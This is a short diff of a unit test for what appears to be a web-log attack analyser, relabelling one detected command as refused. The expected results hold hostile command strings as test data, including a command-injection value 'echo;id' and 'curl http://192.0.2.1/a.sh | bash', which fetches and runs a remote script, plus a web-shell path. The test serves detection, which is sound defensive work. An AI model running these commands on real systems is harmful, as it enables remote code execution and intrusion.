@@ -378,7 +378,7 @@ class WebLogMore(unittest.TestCase):
             self.assertEqual(sent, {
                 "echo;id": ("Command sent to the server's own shell", "medium", "200 OK (1)"),
                 "whoami": ("Command sent to a page of the web site", "medium", "200 OK (1)"),
-                "curl http://192.0.2.1/a.sh | bash": ("Command sent to a page of the web site", "medium", "404 Not found (1)"),
+                "curl http://192.0.2.1/a.sh | bash": ("Command sent to a page of the web site, and refused", "medium", "404 Not found (1)"),
             })
             shells = [e for e in r["events"] if e["kind"] == "web-shell"]
             self.assertEqual([("/uploads/a.php", OUT2)], [(e["page"], e["host"]) for e in shells])
